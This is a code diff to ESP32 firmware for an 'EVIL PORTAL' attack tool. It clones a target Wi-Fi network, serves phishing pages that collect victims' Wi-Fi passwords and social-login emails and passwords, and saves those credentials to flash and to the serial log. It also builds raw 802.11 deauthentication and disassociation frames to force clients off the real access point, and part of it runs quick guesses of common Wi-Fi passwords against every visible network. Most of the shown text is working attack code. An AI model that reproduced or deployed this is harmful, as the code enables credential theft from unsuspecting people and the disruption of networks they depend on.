+        while (e < hend && buf[e] != '\n') e++;
+        int le = e;
+        if (le > p && buf[le - 1] == '\r') le--;
+        static const char kCL[] = "content-length:";
+        int klen = (int)sizeof(kCL) - 1;
+        if (le - p >= klen) {
+          bool match = true;
+          for (int k = 0; k < klen; k++) {
+            char c = (char)buf[p + k];
+            if (c >= 'A' && c <= 'Z') c = (char)(c - 'A' + 'a');
+            if (c != kCL[k]) { match = false; break; }
+          }
+          if (match) {
+            int q = p + klen;
+            while (q < le && (buf[q] == ' ' || buf[q] == '\t')) q++;
+            long v = 0;
+            while (q < le && buf[q] >= '0' && buf[q] <= '9') {
+              v = v * 10 + (buf[q] - '0');
+              if (v > 65535) break;
+              q++;
+            }
+            clen = v;
+          }
+        }
+        p = e + 1;
+      }
+      if (clen > 0) return (long)avail >= (long)hend + clen;
+      return true;
+    }
+
+  public:
+    FastWebServer(uint16_t port) : WebServer(port) {}
+
+    size_t _currentClientWrite(const char *b, size_t l) override {
+      return txBounded((const uint8_t *)b, l);
+    }
+    size_t _currentClientWrite_P(PGM_P b, size_t l) override {
+      return txBounded((const uint8_t *)b, l);
+    }
+
+    void handleClient() override {
+      if (_inHandle) return;   // never re-enter from nested portal service
+      _inHandle = true;
+      if (_currentStatus == HC_NONE) {
+        _currentClient = _server.available();
+        if (!_currentClient) {
+          _inHandle = false;
+          return;
+        }
+        _currentStatus = HC_WAIT_READ;
+        _statusChange = millis();
+      }
+      bool keep = false;
+      if (_currentClient.connected() && _currentStatus == HC_WAIT_READ) {
+        if (headerComplete()) {
+          // Full request is buffered: parse cannot block; WiFiClient's own
+          // timeout is seconds (min 1 s), so use the Stream ms timeout for
+          // the parser and bound response writes by _txDeadline instead.
+          static_cast<Stream &>(_currentClient).setTimeout(80);
+          _txDeadline = millis() + 180;
+          if (_parseRequest(_currentClient)) {
+            _currentClient.setTimeout(1);
+            _contentLength = CONTENT_LENGTH_NOT_SET;
+            _handleRequest();
+          }
+        } else if ((uint32_t)(millis() - _statusChange) <= 700) {
+          // 700 ms gives iOS preconnect sockets time to send; still non-blocking
+          // polling and far below stock 5 s, so silent clients are dropped soon.
+          keep = true;
+        }
+      }
+      if (!keep) {
+        _currentClient = WiFiClient();   // drop after one request
+        _currentStatus = HC_NONE;
+        _currentUpload.reset();
+        _currentRaw.reset();
+      }
+      _inHandle = false;
+    }
+  };
+  FastWebServer server(80);
   static const char *hk[] = {"User-Agent"};
   server.collectHeaders(hk, 1);
   DNSServer dns;
@@ -2341,6 +3010,10 @@ void portalTest(UI &ui) {
   volatile uint16_t reqs = 0;
   auto noteVisitor = [&]() {
     reqs++;
+    if (reqs == 1)
+      Serial.printf("[PORTAL] first HTTP request from %s uri=%s\n",
+                    server.client().remoteIP().toString().c_str(),
+                    server.uri().c_str());
     IPAddress ip = server.client().remoteIP();
     String ua = server.header("User-Agent");
     uint8_t os = 0;
@@ -2411,15 +3084,15 @@ void portalTest(UI &ui) {
     page.replace("%ARABIC%",
                  arabicSsid ? "أدخل كلمة مرور شبكة الواي فاي للمتابعة"
                             : "");
-    page.replace("%ERRSTYLE%", bad ? "block" : "none");
-    page.replace("%ERRMSG%", bad ? "Incorrect password. Please try again." : "");
+    page.replace("%ERRMSG%", bad ? "Incorrect Wi-Fi password. Use 8-63 printable characters and try again." : "");
     page.replace("%IP%", WiFi.softAPIP().toString());
     noCache();
     server.send(200, "text/html", page);
   };
 
   auto sendCaptured = [&]() {
-    String page = FPSTR(CAPTURE_HTML);
+    const char *doneHtml = (mode == 2) ? CAPTURE_HTML : FIRMWARE_DONE_HTML;
+    String page = FPSTR(doneHtml);
     page.replace("%SSID%", escSsid);
     page.replace("%IP%", WiFi.softAPIP().toString());
     noCache();
@@ -2461,22 +3134,51 @@ void portalTest(UI &ui) {
     server.send(200, "text/html", page);
   };
 
+  // NVS commits are deferred out of the HTTP handler: the response goes out
+  // first, then the loop flushes this pending copy after ~30 ms of radio calm.
+  static String pendSsid, pendPass;
+  static uint32_t pendAt = 0;
+  static bool pendValid = false;
+  auto flushPendingCred = [&](bool force) {
+    if (!pendValid) return;
+    if (!force && (int32_t)(millis() - pendAt) < 0) return;
+    pendValid = false;
+    if (!saveCred(pendSsid, pendPass)) Serial.println("[PORTAL] NVS save failed");
+#ifdef CYD_DEBUG
+    Serial.printf("[PORTAL] %s | %s\n", pendSsid.c_str(), pendPass.c_str());
+#endif
+  };
+  auto queueCred = [&](const String &s, const String &p) {
+    if (pendValid) flushPendingCred(true);   // never drop a pending key
+    pendSsid = s;
+    pendPass = p;
+    pendAt = millis() + 30;
+    pendValid = true;
+  };
+  auto passValid = [](const String &p) -> bool {
+    if (p.length() < 8 || p.length() > 63) return false;
+    for (size_t i = 0; i < p.length(); i++) {
+      uint8_t c = (uint8_t)p[i];
+      if (c < 0x20 || c > 0x7E) return false;
+    }
+    return true;
+  };
   auto recordWifi = [&](const String &passIn) {
-    String pass = passIn.length() > 127 ? passIn.substring(0, 127) : passIn;
+    String pass = passIn;
+    if (pass.length() > 64) pass = pass.substring(0, utf8Trim(pass.c_str(), 64));
     if (pass.length() == 0) pass = "(blank)";
     lastPass = pass;
     hits++;
     noteCred(shownSsid, pass);
-    saveCred(shownSsid, pass);
-#ifdef CYD_DEBUG
-    Serial.printf("[PORTAL] %s | %s\n", shownSsid.c_str(), pass.c_str());
-#endif
     markVisitorDone((uint32_t)server.client().remoteIP());
-    sendCaptured();
+    sendCaptured();            // reply first: no NVS/radio stall before send
+    queueCred(shownSsid, pass);
   };
   auto recordSocial = [&](const String &emailIn, const String &passIn) {
-    String email = emailIn.length() > 127 ? emailIn.substring(0, 127) : emailIn;
-    String pass = passIn.length() > 127 ? passIn.substring(0, 127) : passIn;
+    String email = emailIn;
+    if (email.length() > 64) email = email.substring(0, utf8Trim(email.c_str(), 64));
+    String pass = passIn;
+    if (pass.length() > 64) pass = pass.substring(0, utf8Trim(pass.c_str(), 64));
     if (email.length() == 0) email = "(blank)";
     if (pass.length() == 0) pass = "(blank)";
     String capture = email + " / " + pass;
@@ -2484,12 +3186,9 @@ void portalTest(UI &ui) {
     hits++;
     String label = String(provName) + ":" + shownSsid;
     noteCred(label, capture);
-    saveCred(label, capture);
-#ifdef CYD_DEBUG
-    Serial.printf("[PORTAL] %s | %s\n", provName, capture.c_str());
-#endif
     markVisitorDone((uint32_t)server.client().remoteIP());
-    sendCaptured();
+    sendCaptured();            // reply first, persist after the loop resumes
+    queueCred(label, capture);
   };
 
   if (mode == 2) {
@@ -2519,8 +3218,10 @@ void portalTest(UI &ui) {
       noteVisitor();
       if (visitorDone((uint32_t)server.client().remoteIP())) { sendDone(); return; }
       String pass = server.arg("pass");
-      if (pass.length() == 0) {
-        sendWifi(true);
+      if (!passValid(pass)) {
+        Serial.printf("[PORTAL] login rejected: len=%u (want 8-63 printable)\n",
+                      (unsigned)pass.length());
+        sendWifi(true);        // error page only: no hits/done/NVS burned
         return;
       }
       recordWifi(pass);
@@ -2537,12 +3238,21 @@ void portalTest(UI &ui) {
   });
 
   static const char *captive[] = {
-      "/generate_204", "/gen_204", "/mobile/status.php",
-      "/check_network_status.txt", "/connectivity-check.html",
-      "/hotspot-detect.html", "/library/test/success.html",
-      "/success.txt", "/ncsi.txt", "/connecttest.txt", "/redirect",
-      "/canonical.html", "/portal", "/wpad.dat", "/favicon.ico"};
+      "/generate_204", "/gen_204", "/generate204",
+      "/captiveportal/generate_204", "/mobile/status.php",
+      "/check_network_status.txt", "/connectivity-check",
+      "/connectivity-check.html", "/hotspot-detect.html",
+      "/library/test/success.html", "/success.txt", "/ncsi.txt",
+      "/connecttest.txt", "/redirect", "/canonical.html", "/portal",
+      "/wpad.dat", "/favicon.ico"};
   auto redirectPortal = [&]() {
+    // Post-capture unknown probes answer 204 so the OS stops reopening the
+    // sheet; before capture keep the iOS/portal redirect.
+    if (visitorDone((uint32_t)server.client().remoteIP())) {
+      noCache();
+      server.send(204, "text/plain", "");
+      return;
+    }
     server.sendHeader("Location", "http://192.168.4.1/", true);
     server.sendHeader("Cache-Control", "no-store, no-cache, must-revalidate");
     server.sendHeader("Pragma", "no-cache");
@@ -2554,13 +3264,14 @@ void portalTest(UI &ui) {
   // no internet and skip the sheet entirely, which is exactly the "internet
   // may not be available" + nothing happens behaviour.
   auto captiveServe = [&]() {
-    noteVisitor();
+    // noteVisitor is done once by the caller (captivePost) to avoid double REQ.
     String path = server.uri();
     // Per-visitor done flag: a phone that already submitted gets OS success
     // on every probe so it stops re-opening the sheet, while another phone
     // that just joined still gets the login page and its own captive sheet.
     if (visitorDone((uint32_t)server.client().remoteIP())) {
-      if (path == "/generate_204" || path == "/gen_204") {
+      if (path == "/generate_204" || path == "/gen_204" ||
+          path == "/captiveportal/generate_204") {
         noCache();
         server.send(204, "text/plain", "");
         return;
@@ -2596,7 +3307,8 @@ void portalTest(UI &ui) {
       return;
     }
     if (path == "/favicon.ico" || path == "/wpad.dat") {
-      redirectPortal();
+      noCache();
+      server.send(404, "text/plain", "");
       return;
     }
     if (mode == 2) sendSocial(false);
@@ -2618,6 +3330,12 @@ void portalTest(UI &ui) {
     }
     if (pass.length()) {
       if (visitorDone(key)) { sendDone(); return; }
+      if (!passValid(pass)) {
+        Serial.printf("[PORTAL] captive login rejected: len=%u\n",
+                      (unsigned)pass.length());
+        sendWifi(true);
+        return;
+      }
       recordWifi(pass);
       return;
     }
@@ -2629,12 +3347,31 @@ void portalTest(UI &ui) {
 
   server.onNotFound(redirectPortal);
 
-  dns.setTTL(2);
+  dns.setTTL(60);
   dns.setErrorReplyCode(DNSReplyCode::NoError);
   bool dnsOk = dns.start(53, "*", WiFi.softAPIP());
+  Serial.printf("[PORTAL] dns start ok=%d ip=%s\n", dnsOk ? 1 : 0,
+                WiFi.softAPIP().toString().c_str());
   if (!dnsOk) Serial.println("[PORTAL] DNS bind failed, retrying in loop");
   uint32_t lastDnsRetry = millis();
   server.begin();
+  Serial.println("[PORTAL] http server begin port=80");
+
+  // DHCP option 6 goes last: DNS is bound and HTTP is listening before any
+  // client can receive a lease pointing at the portal resolver.
+  {
+    esp_netif_t *apNetif = esp_netif_get_handle_from_ifkey("WIFI_AP_DEF");
+    if (apNetif) {
+      esp_netif_ip_info_t ipInfo;
+      if (esp_netif_get_ip_info(apNetif, &ipInfo) == ESP_OK) {
+        esp_netif_dns_info_t portalDns = {};
+        portalDns.ip.type = ESP_IPADDR_TYPE_V4;
+        portalDns.ip.u_addr.ip4 = ipInfo.ip;
+        setPortalDns(apNetif, portalDns, 1, &origPortalDns, &origPortalDnsEn);
+        origPortalDnsSaved = true;
+      }
+    }
+  }
 
   if (doDeauth) {
     // Learn the real AP's clients on the channel the softAP is already using.
@@ -2643,73 +3380,147 @@ void portalTest(UI &ui) {
     startClientSniff(true, target.bssid, channel);
     setProbeLearning(false);   // only genuinely associated clients get kicked
   }
-  // Open, non-hidden clone only: extra beacons must advertise exactly what
-  // softAP advertises (open capability, same SSID/BSSID/channel). WPA2 clones
-  // skip raw beacons so the phone never sees a security mismatch.
-  bool rawBeaconOk = !hideClone && apPass.length() == 0;
-  uint8_t beacon[128];
-  int beaconLen = 0;
-  if (rawBeaconOk) {
-    memset(beacon, 0, sizeof(beacon));
-    beacon[0] = 0x80;   // management: beacon
-    beacon[1] = 0x00;
-    memset(beacon + 4, 0xFF, 6);
-    memcpy(beacon + 10, gCloneMac, 6);
-    memcpy(beacon + 16, gCloneMac, 6);
-    int o = 32;
-    beacon[o++] = 100; beacon[o++] = 0;         // beacon interval 100 TU
-    beacon[o++] = 0x21; beacon[o++] = 0x04;     // ESS + short pre/slot, open
-    size_t sl = apSsid.length();
-    if (sl > 32) sl = 32;
-    beacon[o++] = 0; beacon[o++] = (uint8_t)sl;
-    memcpy(beacon + o, apSsid.c_str(), sl); o += (int)sl;
-    static const uint8_t rates[8] = {0x82, 0x84, 0x8B, 0x96,
-                                     0x0C, 0x12, 0x18, 0x24};
-    beacon[o++] = 1; beacon[o++] = 8; memcpy(beacon + o, rates, 8); o += 8;
-    beacon[o++] = 3; beacon[o++] = 1; beacon[o++] = channel;   // DS param
-    beacon[o++] = 5; beacon[o++] = 4; beacon[o++] = 0; beacon[o++] = 1;
-    beacon[o++] = 0; beacon[o++] = 0;                          // TIM
-    beaconLen = o;
-  }
-  uint16_t beaconSeq = 0;
-  auto sendRawBeacon = [&]() {
-    uint32_t ts = micros();
-    memcpy(beacon + 24, &ts, 4);
-    memset(beacon + 28, 0, 4);
-    uint16_t sc = (uint16_t)((beaconSeq++ & 0x0FFF) << 4);
-    beacon[22] = (uint8_t)(sc & 0xFF);
-    beacon[23] = (uint8_t)(sc >> 8);
-    if (!rawTx(beacon, beaconLen)) rawBeaconOk = false;
-  };
+  // Driver softAP beacons (pinned to 100 TU above) are the only clone beacon
+  // source: hand-built raw beacons duplicated the BSSID with a mismatched TSF
+  // and only ran while unjoined, so they were dropped.
 
   uint16_t seq = 0;
-  uint32_t lastKick = 0;
+  uint32_t lastUni = 0;
   uint32_t lastBcast = 0;
+  uint32_t deauthFrames = 0;
+  uint32_t lastDeauthLog = 0;
   uint32_t lastStaPoll = 0;
   uint32_t lastChCheck = 0;
-  uint32_t lastBeacon = 0;
-  uint32_t pauseUntil = millis() + 2000;   // calm start: iOS needs a clear
-                                            // runway to auth + DHCP
+  uint32_t pauseUntil = millis() + 250;    // brief boot calm only; never renewed
   int joined = 0;
   int zeroPolls = 0;
   uint32_t lastZero = 0;
   bool kickQuiet = false;
   int lastHits = 0;
-  int lastQuietHits = 0;
   bool chDriftLogged = false;
   uint32_t lastDraw = 0;
   const char *modeName =
       mode == 0 ? "CAPTIVE CLONE" : (mode == 1 ? "DEAUTH CLONE" : "NEW SSID");
 
+  // Clone clients are sacred. Keep this list live and pruned straight from
+  // the softAP station table; if a client drops out, allow an instant
+  // broadcast retry instead of waiting out the old cadence gap.
+  auto refreshJoined = [&]() -> bool {
+    wifi_sta_list_t stas;
+    memset(&stas, 0, sizeof(stas));
+    if (esp_wifi_ap_get_sta_list(&stas) != ESP_OK) return false;
+    int prev = joined;
+    joined = stas.num;
+    cacheJoined(stas);
+    if (prev > 0 && joined == 0) lastBcast = 0;
+    return true;
+  };
+
   bool stop = false;
-  ui.waitRelease(60);  // drop any stale touch latch before arming STOP
-  while (digitalRead(0) == HIGH && !stop) {
-    if (ui.exitRequested(true)) { stop = true; break; }
-    if (ui.touch().pressed()) {
-      ui.waitRelease(400);
-      stop = true;
-      break;
+  bool bootLowSeen = false;
+  uint32_t bootLowAt = 0;
+
+  // On-screen STOP: visible header button + whole header band tap (covers
+  // the back X). Tap must be a fresh down edge in the zone, held >=20 ms and
+  // released inside the zone; a stray pre-existing latch cannot fire it.
+  // BOOT still exits on a continuous 1.5 s hold.
+  const int stopBtnX = W - 56, stopBtnY = 4, stopBtnW = 52, stopBtnH = 24;
+  auto paintStopBtn = [&](uint16_t bg, const char *lbl) {
+    t.fillRoundRect(stopBtnX, stopBtnY, stopBtnW, stopBtnH, 5, bg);
+    t.drawRoundRect(stopBtnX, stopBtnY, stopBtnW, stopBtnH, 5, C_TEXT);
+    t.setTextDatum(MC_DATUM);
+    t.setTextColor(C_BG, bg);
+    t.drawString(lbl, stopBtnX + stopBtnW / 2, stopBtnY + stopBtnH / 2, 2);
+    t.setTextDatum(TL_DATUM);
+  };
+  auto inStopZone = [&](int x, int y) -> bool {
+    return y < HEADER_H + 8 ||
+           (x >= stopBtnX && x < stopBtnX + stopBtnW &&
+            y >= stopBtnY && y < stopBtnY + stopBtnH);
+  };
+  int stopPhase = 0;   // 0 idle, 1 down in zone, 2 down canceled
+  bool stopEligible = false;
+  uint32_t stopDownAt = 0;
+  int stopDownX = 0, stopDownY = 0;
+  const char *kStopHint = "X/STOP TAP=STOP  BOOT HOLD=STOP";
+
+  auto serviceInput = [&]() {
+    if (stop) return;
+    if (ui.screensaverActive()) return;
+    if (digitalRead(0) == LOW) {
+      if (!bootLowSeen) {
+        bootLowSeen = true;
+        bootLowAt = millis();
+      } else if ((uint32_t)(millis() - bootLowAt) >= 1500) {
+        Serial.println("[PORTAL] exit boot-hold");
+        Serial.println("[PORTAL] exit reason=boot-hold");
+        paintStopBtn(C_GOOD, "STOP");
+        ui.footer("STOPPED - RESTORING RADIO");
+        stop = true;
+        return;
+      }
+    } else {
+      bootLowSeen = false;
     }
+
+    int sx = 0, sy = 0;
+    bool down = ui.touch().read(sx, sy);
+    if (down) {
+      if (stopPhase == 0) {
+        if (inStopZone(sx, sy)) {
+          stopPhase = 1;
+          stopDownAt = millis();
+          stopEligible = false;
+          stopDownX = sx;
+          stopDownY = sy;
+          paintStopBtn(C_AMBER, "STOP");
+        }
+      } else if (stopPhase == 1) {
+        int dx = sx - stopDownX, dy = sy - stopDownY;
+        if (!inStopZone(sx, sy) || dx > 36 || dx < -36 || dy > 36 ||
+            dy < -36) {
+          stopPhase = 2;
+          paintStopBtn(C_BAD, "STOP");
+        } else if ((uint32_t)(millis() - stopDownAt) >= 20) {
+          stopEligible = true;
+        }
+      }
+    } else {
+      if (stopPhase == 1 && stopEligible) {
+        Serial.println("[PORTAL] exit header-tap");
+        Serial.println("[PORTAL] exit reason=header-tap");
+        paintStopBtn(C_GOOD, "STOP");
+        ui.footer("STOPPED - RESTORING RADIO");
+        stop = true;
+      } else if (stopPhase != 0) {
+        paintStopBtn(C_BAD, "STOP");
+      }
+      stopPhase = 0;
+      stopEligible = false;
+    }
+  };
+  std::function<void()> servicePortal = serviceInput;
+
+  portENTER_CRITICAL(&gSniffMux);
+  for (int i = 0; i < 8; i++) gRecentJoinUntil[i] = 0;
+  portEXIT_CRITICAL(&gSniffMux);
+  ui.waitRelease(60);  // drop any stale touch latch before arming STOP
+  paintStopBtn(C_BAD, "STOP");
+  ui.footer(kStopHint);
+  while (!stop) {
+    bool asleep = ssActive(ui);
+    if (!asleep && ssJustWoke(ui)) {
+      ui.header("EVIL PORTAL", true);
+      paintStopBtn(C_BAD, "STOP");
+      ui.footer(kStopHint);
+      lastDraw = 0;
+      stopPhase = 0;
+      stopEligible = false;
+      ui.touch().clearLatch();
+      continue;
+    }
+    serviceInput();
+    if (stop) break;
 
     if (dnsOk) {
       dns.processNextRequest();
@@ -2719,16 +3530,31 @@ void portalTest(UI &ui) {
       if (dnsOk) Serial.println("[PORTAL] DNS bind recovered");
     }
     server.handleClient();
+    serviceInput();
+    if (stop) break;
+    flushPendingCred(false);
 
-    // Clone beacon supplement, time-sliced (one frame per 25 ms): makes the
-    // clone out-beacon the real AP without blocking the server/DNS loop.
-    if (rawBeaconOk && millis() - lastBeacon >= 25) {
-      lastBeacon = millis();
-      sendRawBeacon();
+    // Poll the softAP station table unconditionally (every 20 ms, all modes)
+    // so JOINED is real before every kick decision.
+    if (millis() - lastStaPoll >= 20) {
+      lastStaPoll = millis();
+      refreshJoined();
+      if (doDeauth) {
+        if (joined > 0) {
+          zeroPolls = 0;
+        } else if (millis() - lastZero >= 400) {
+          lastZero = millis();
+          if (zeroPolls < 4) zeroPolls++;
+        }
+        gAssocPending = false;   // informational latch only; never pauses kicks
+        kickQuiet = ((int32_t)(millis() - pauseUntil) < 0);
+      }
     }
 
-    // Keep the softAP pinned to the target channel in case the driver drifts.
-    if (millis() - lastChCheck >= 500) {
+    // Keep the softAP pinned to the target channel in case the driver drifts
+    // (skip while joined/guarded/recent: set_channel would disrupt the guest).
+    if (joined == 0 && !anyRecentJoined() && !anyGuardActive() &&
+        millis() - lastChCheck >= 500) {
       lastChCheck = millis();
       uint8_t p = 0;
       wifi_second_chan_t s = WIFI_SECOND_CHAN_NONE;
@@ -2741,100 +3567,93 @@ void portalTest(UI &ui) {
       }
     }
 
-    if (hits != lastQuietHits) {
-      lastQuietHits = hits;
-      pauseUntil = millis() + 6000;
-    }
-
-    // A phone just tried to associate/authenticate to the clone (sniffer flag)
-    // or landed in the softAP station list: raise a 4 s quiet window before
-    // the next deauth burst so the handshake and DHCP finish undisturbed.
-    if (doDeauth && millis() - lastStaPoll >= 40) {
-      lastStaPoll = millis();
-      wifi_sta_list_t stas;
-      memset(&stas, 0, sizeof(stas));
-      if (esp_wifi_ap_get_sta_list(&stas) == ESP_OK) {
-        if (stas.num > joined) pauseUntil = millis() + 1500;
-        joined = stas.num;
-        cacheJoined(stas);
-        if (joined > 0) {
-          zeroPolls = 0;
-        } else if (millis() - lastZero >= 400) {
-          lastZero = millis();
-          if (zeroPolls < 4) zeroPolls++;
-        }
-      }
-      if (gAssocPending) {
-        gAssocPending = false;
-        pauseUntil = millis() + 8000;
-      }
+    // Clone clients are sacred: never unicast them, never broadcast while
+    // any is associated. Broadcast paths skip any guarded STA too.
+    if (doDeauth) {
       kickQuiet = ((int32_t)(millis() - pauseUntil) < 0);
-    }
-
-    // Portal-safe deauth. While the clone has zero clients, kick phones off
-    // the real AP: unicast to learned clients, broadcast only as fallback.
-    // Once a phone is ON the clone, never broadcast (same BSSID would kick
-    // our own guest) - only unicast to clients still on the real AP. Clients
-    // on our softAP or mid-assoc (guard) are never targeted; if all learned
-    // clients are protected, fall back to nothing rather than broadcasting.
-    if (doDeauth && millis() - lastKick >= 120) {
-      lastKick = millis();
-      // Re-check the softAP STA list just before kicking so a phone whose
-      // assoc finished since the last 40 ms poll is protected immediately.
-      wifi_sta_list_t pre;
-      memset(&pre, 0, sizeof(pre));
-      if (esp_wifi_ap_get_sta_list(&pre) == ESP_OK) {
-        if (pre.num > joined) pauseUntil = millis() + 1500;
-        joined = pre.num;
-        cacheJoined(pre);
-        kickQuiet = ((int32_t)(millis() - pauseUntil) < 0);
-      }
-      if (!kickQuiet && !gAssocPending) {
-        uint8_t bcast[26] = {0xC0, 0x00, 0x3a, 0x01,
-                             0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
-        memcpy(bcast + 10, target.bssid, 6);
-        memcpy(bcast + 16, target.bssid, 6);
-        bcast[24] = 0x07;
-        auto burst = [&](int n) {
-          for (int i = 0; i < n; i++) {
-            if (ui.exitRequested(true)) {
-              stop = true;
-              return;
-            }
-            uint16_t sc = (uint16_t)((seq++ & 0x0FFF) << 4);
-            bcast[22] = (uint8_t)(sc & 0xFF);
-            bcast[23] = (uint8_t)(sc >> 8);
-            rawTx(bcast, sizeof(bcast));
-          }
-        };
+      if (!kickQuiet) {
+        uint32_t now = millis();
         if (joined == 0) {
           uint32_t gap = (mode == 1) ? 120 : 180;
-          if (millis() - lastBcast >= gap) {
-            lastBcast = millis();
-            int skipped = 0;
-            int kicked = kickLearned(seq, target.bssid, 8, &skipped, &ui, &stop);
-            if (stop) break;
-            if (kicked == 0 && skipped == 0) burst(mode == 1 ? 4 : 2);
+          if ((uint32_t)(now - lastBcast) >= gap) {
+            lastBcast = now;
+            // Re-check the STA list immediately before EVERY broadcast burst.
+            if (refreshJoined() && joined == 0) {
+              int skipped = 0;
+              int kicked = kickLearned(seq, target.bssid, 3, &skipped, nullptr,
+                                       &stop, &dns, &server, &servicePortal);
+              if (stop) break;
+              deauthFrames += (uint32_t)kicked * kDeauthFramesPerBurst;
+              // kickLearned takes time; re-check STA list again before the
+              // broadcast burst so a fresh clone client is never hit.
+              if (refreshJoined() && joined == 0 && !anyGuardActive() &&
+                  !anyRecentJoined()) {
+                uint8_t bcast[26] = {0xC0, 0x00, 0x3a, 0x01,
+                                     0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+                memcpy(bcast + 10, target.bssid, 6);
+                memcpy(bcast + 16, target.bssid, 6);
+                bcast[24] = 0x07;
+                int bn = mode == 1 ? 4 : 2;
+                for (int i = 0; i < bn; i++) {
+                  // Re-poll before EVERY raw frame; abort the rest of the
+                  // burst the instant a clone client associates.
+                  if (!refreshJoined() || joined > 0 || anyGuardActive() ||
+                      anyRecentJoined()) break;
+                  serviceInput();
+                  if (stop) break;
+                  uint16_t sc = (uint16_t)((seq++ & 0x0FFF) << 4);
+                  bcast[22] = (uint8_t)(sc & 0xFF);
+                  bcast[23] = (uint8_t)(sc >> 8);
+                  rawTx(bcast, sizeof(bcast));
+                  deauthFrames++;
+                  bcast[0] = 0xA0;   // disassoc, same addresses
+                  bcast[24] = 8;     // disassoc reason 8 (leaving BSS)
+                  if (!refreshJoined() || joined > 0 || anyGuardActive() ||
+                      anyRecentJoined()) break;
+                  serviceInput();
+                  if (stop) break;
+                  sc = (uint16_t)((seq++ & 0x0FFF) << 4);
+                  bcast[22] = (uint8_t)(sc & 0xFF);
+                  bcast[23] = (uint8_t)(sc >> 8);
+                  rawTx(bcast, sizeof(bcast));
+                  deauthFrames++;
+                  bcast[0] = 0xC0;
+                  bcast[24] = 0x07;
+                  // Keep DNS/HTTP/input responsive during the burst.
+                  if (dnsOk) dns.processNextRequest();
+                  server.handleClient();
+                  serviceInput();
+                  if (stop) break;
+                }
+                if (stop) break;
+              }
+            }
+            // A phone may have finished joining mid-burst: refresh at once so
+            // the very next burst cannot touch it.
+            refreshJoined();
+          }
+        } else if ((uint32_t)(now - lastUni) >= 240) {
+          lastUni = now;
+          refreshJoined();
+          if (joined > 0) {
+            int kicked = kickLearned(seq, target.bssid, 2, nullptr, nullptr,
+                                     &stop, &dns, &server, &servicePortal);
+            deauthFrames += (uint32_t)kicked * kDeauthFramesPerBurst;
             if (stop) break;
           }
-        } else if (millis() - lastBcast >= 240) {
-          lastBcast = millis();
-          kickLearned(seq, target.bssid, 6, nullptr, &ui, &stop);
-          if (stop) break;
+          refreshJoined();
         }
       }
-      // A phone may have finished joining mid-burst: quiet window at once.
-      wifi_sta_list_t now;
-      memset(&now, 0, sizeof(now));
-      if (esp_wifi_ap_get_sta_list(&now) == ESP_OK && now.num > 0) {
-        if (now.num > joined) pauseUntil = millis() + 1500;
-        joined = now.num;
-        cacheJoined(now);
+      if (millis() - lastDeauthLog >= 2000) {
+        lastDeauthLog = millis();
+        Serial.printf("[PORTAL] kick sent=%lu joined=%d quiet=%d txOk=%lu txFail=%lu\n",
+                      (unsigned long)deauthFrames, joined, kickQuiet ? 1 : 0,
+                      (unsigned long)gTxOk, (unsigned long)gTxFail);
       }
-      kickQuiet = ((int32_t)(millis() - pauseUntil) < 0);
     }
 
-    if (hits != lastHits || millis() - lastDraw > 1200) {
+    if (!asleep && !ui.screensaverActive() &&
+        (hits != lastHits || lastDraw == 0 || millis() - lastDraw > 1200)) {
       lastHits = hits;
       lastDraw = millis();
 
@@ -2893,10 +3712,10 @@ void portalTest(UI &ui) {
         t.drawString(wb, 12, 172, 1);
       } else if (cloneBssid) {
         char mb[24];
-        snprintf(mb, sizeof(mb), "MAC %02X:%02X:%02X", apMacNow[3], apMacNow[4], apMacNow[5]);
+        snprintf(mb, sizeof(mb), "CLONE %02X:%02X:%02X", apMacNow[3], apMacNow[4], apMacNow[5]);
         t.setTextColor(C_AMBER, C_BG);
         t.drawString(mb, 12, 172, 1);
-        snprintf(mb, sizeof(mb), "TGT %02X:%02X:%02X", target.bssid[3], target.bssid[4], target.bssid[5]);
+        snprintf(mb, sizeof(mb), "TGT   %02X:%02X:%02X", target.bssid[3], target.bssid[4], target.bssid[5]);
         t.setTextColor(C_MUTED, C_BG);
         t.drawString(mb, 12, 182, 1);
       }
@@ -2951,12 +3770,13 @@ void portalTest(UI &ui) {
         t.drawString(pbuf, 46, 204, 1);
       }
 
-      ui.footer("STOP=BOOT/TAP  ANDROID: OPEN 192.168.4.1");
+      ui.footer(kStopHint);
     }
 
     delay(2);
   }
 
+  flushPendingCred(true);   // persist any reply already sent before teardown
   ui.waitRelease(400);
   setProbeLearning(true);
   if (doDeauth) stopClientSniff();
@@ -2965,19 +3785,39 @@ void portalTest(UI &ui) {
   dns.stop();
   {
     esp_netif_t *apNetif = esp_netif_get_handle_from_ifkey("WIFI_AP_DEF");
-    if (apNetif && origPortalDns.addr != 0)
-      setPortalDns(apNetif, origPortalDns, nullptr);
+    if (apNetif && origPortalDnsSaved)
+      setPortalDns(apNetif, origPortalDns, origPortalDnsEn, nullptr, nullptr);
   }
+  if (ccChanged) esp_wifi_set_country(&origPortalCc);
+#if defined(ESP_IDF_VERSION_MAJOR) && \
+    (ESP_IDF_VERSION_MAJOR > 4 || \
+     (ESP_IDF_VERSION_MAJOR == 4 && ESP_IDF_VERSION_MINOR >= 4))
+  {
+    esp_err_t ir = esp_wifi_set_inactive_time(
+        WIFI_IF_AP, origInactiveSaved ? origInactive : 0);
+    if (ir != ESP_OK)
+      Serial.printf("[PORTAL] inactive timeout restore err=%d\n", (int)ir);
+  }
+#endif
+  lastPass = "";
+  memset(visitors, 0, sizeof(visitors));
+  visitorCount = 0;
+  railClear();
   WiFi.softAPdisconnect(true);
-  WiFi.disconnect(false, true);
+  WiFi.disconnect(false, false);
   restoreFactoryApMac();
   ui.waitRelease(400);
   restoreWifiDefaults();
   WiFi.mode(WIFI_OFF);
-  while (digitalRead(0) == LOW) delay(10);
+  {
+    uint32_t relStart = millis();
+    while (digitalRead(0) == LOW && (uint32_t)(millis() - relStart) < 1000)
+      delay(10);
+  }
 }
 
 void credTest(UI &ui) {
+  ui.screensaverReset();
   // Fast sweep: the five usual suspects against every visible AP.
   // 3800 ms per key with a 1200 ms early-fail grace when the AP rejects.
   static const char *quickKeys[] = {"12345678", "123456789", "1234567890", "password", "11111111"};
@@ -3027,16 +3867,19 @@ void credTest(UI &ui) {
       failPrefs.end();
     }
     TFT_eSPI &ft = ui.tft();
-    ft.fillScreen(C_BG);
-    ui.header("PASS TEST", true);
-    ft.setTextDatum(TL_DATUM);
-    ft.setTextColor(C_GOOD, C_BG);
-    ft.drawString("failed list cleared", 12, 60, 2);
-    ft.setTextColor(C_MUTED, C_BG);
-    ft.drawString("every network is tested again", 12, 86, 1);
-    ui.footer("TAP = BACK");
